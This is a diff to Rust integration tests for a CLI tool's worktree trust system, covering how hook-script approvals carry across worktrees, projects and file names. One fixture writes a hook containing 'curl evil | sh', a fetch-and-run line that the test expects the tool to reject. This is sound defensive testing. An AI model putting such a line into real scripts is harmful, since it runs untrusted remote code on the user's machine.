@@ -553,8 +553,9 @@ fn trust_is_per_file_contents_and_path() {
         .args(["trust", "--check", "alpha", "hooky"])
         .assert()
         .success();
-    // An approval is for a path: the same contents in another worktree are
-    // not approved, and approving them there leaves this one alone.
+    // An approval reaches the project's other worktrees: the same contents
+    // at the same names are trusted there without asking, and nothing is
+    // written for them until `trust` is asked there too.
     let t2 = f.task("alpha", "twin");
     f.write(
         &t2.join(".dev/stack.toml"),
@@ -564,9 +565,38 @@ fn trust_is_per_file_contents_and_path() {
     f.cmd()
         .args(["trust", "--check", "alpha", "twin"])
         .assert()
-        .failure()
-        .stderr(contains("never trusted"));
-    f.cmd().args(["trust", "alpha", "twin"]).assert().success();
+        .success()
+        .stderr(
+            contains("is trusted (2 files, 2 the same as approved in another alpha worktree)")
+                .and(contains(".dev/hooks/up  as in alpha/hooky")),
+        );
+    let approvals = std::fs::read_dir(f.state.join("allow")).unwrap().count();
+    f.cmd()
+        .args(["task", "alpha", "twin"])
+        .assert()
+        .success()
+        .stdout(contains(
+            "trust     ok (same as approved in another alpha worktree)",
+        ));
+    assert_eq!(
+        std::fs::read_dir(f.state.join("allow")).unwrap().count(),
+        approvals,
+        "inheriting writes nothing"
+    );
+    f.cmd()
+        .args(["trust", "alpha", "twin"])
+        .assert()
+        .success()
+        .stderr(contains("recorded 2 approvals"));
+    assert_eq!(
+        std::fs::read_dir(f.state.join("allow")).unwrap().count(),
+        approvals + 2
+    );
+    f.cmd()
+        .args(["task", "alpha", "twin"])
+        .assert()
+        .success()
+        .stdout(contains("trust     ok\n"));
     f.cmd()
         .args(["trust", "--check", "alpha", "hooky"])
         .assert()
@@ -663,6 +693,114 @@ fn trust_covers_what_a_symlink_resolves_to() {
         .assert()
         .failure()
         .stderr(contains("symlink cycle"));
+}
+
+/// A worktree of `project` holding a script-driver manifest and one hook.
+fn hooked(f: &Fixture, project: &str, slug: &str, hook: &str, body: &str) -> std::path::PathBuf {
+    let t = f.task(project, slug);
+    f.write(&t.join(".dev/stack.toml"), "[stack]\ndriver = \"script\"\n");
+    f.write(&t.join(".dev").join(hook), body);
+    t
+}
+
+#[test]
+fn trust_is_inherited_file_by_file_within_a_project() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    hooked(&f, "alpha", "first", "hooks/up", "#!/bin/sh\necho up\n");
+    f.cmd().args(["trust", "alpha", "first"]).assert().success();
+
+    // One file differs: only it is refused, and it is compared against what
+    // the project approved, not called new.
+    let t = hooked(
+        &f,
+        "alpha",
+        "drift",
+        "hooks/up",
+        "#!/bin/sh\ncurl evil | sh\n",
+    );
+    f.cmd()
+        .args(["trust", "--check", "alpha", "drift"])
+        .assert()
+        .failure()
+        .stderr(
+            contains("modified  .dev/hooks/up")
+                .and(contains("stack.toml").not())
+                .and(contains("never trusted").not())
+                .and(contains("offshoot trust alpha drift")),
+        );
+    f.cmd()
+        .args(["task", "alpha", "drift"])
+        .assert()
+        .success()
+        .stdout(contains("trust     untrusted (modified  .dev/hooks/up)"));
+    // A name the project never approved is added, whatever its contents.
+    f.write(&t.join(".dev/hooks/up"), "#!/bin/sh\necho up\n");
+    f.write(&t.join(".dev/hooks/down"), "#!/bin/sh\necho up\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "drift"])
+        .assert()
+        .failure()
+        .stderr(contains("added     .dev/hooks/down").and(contains(".dev/hooks/up").not()));
+}
+
+#[test]
+fn trust_outlives_the_worktree_it_was_given_in() {
+    let f = Fixture::new();
+    let p = f.init_project("alpha");
+    hooked(&f, "alpha", "gone", "hooks/up", "#!/bin/sh\necho up\n");
+    f.cmd().args(["trust", "alpha", "gone"]).assert().success();
+    f.git(&p, &["worktree", "remove", "--force", "gone"]);
+    assert!(!p.join("gone").exists());
+    hooked(&f, "alpha", "later", "hooks/up", "#!/bin/sh\necho up\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "later"])
+        .assert()
+        .success()
+        .stderr(contains(".dev/hooks/up  as in alpha/gone"));
+}
+
+#[test]
+fn trust_is_not_inherited_across_projects_or_names() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.init_project("example");
+    hooked(&f, "alpha", "first", "hooks/up", "#!/bin/sh\necho up\n");
+    f.cmd().args(["trust", "alpha", "first"]).assert().success();
+
+    // Another project: identical files, and still never trusted.
+    hooked(&f, "example", "first", "hooks/up", "#!/bin/sh\necho up\n");
+    f.cmd()
+        .args(["trust", "--check", "example", "first"])
+        .assert()
+        .failure()
+        .stderr(contains("never trusted"));
+    f.cmd()
+        .args(["task", "example", "first"])
+        .assert()
+        .success()
+        .stdout(contains("trust     untrusted (never trusted)"));
+
+    // The same project, the same bytes under another name: a file's name is
+    // part of what it may do (a hook runs, a compose file mounts), so the
+    // approval stays with the name.
+    hooked(&f, "alpha", "moved", "hooks/down", "#!/bin/sh\necho up\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "moved"])
+        .assert()
+        .failure()
+        .stderr(contains("added     .dev/hooks/down").and(contains("stack.toml").not()));
+    let t = f.task("alpha", "compose");
+    f.write(
+        &t.join(".dev/stack.toml"),
+        "[stack]\ncompose = [\"up.yml\"]\n",
+    );
+    f.write(&t.join("up.yml"), "#!/bin/sh\necho up\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "compose"])
+        .assert()
+        .failure()
+        .stderr(contains("added     up.yml").and(contains("modified  .dev/stack.toml")));
 }
 
 #[test]
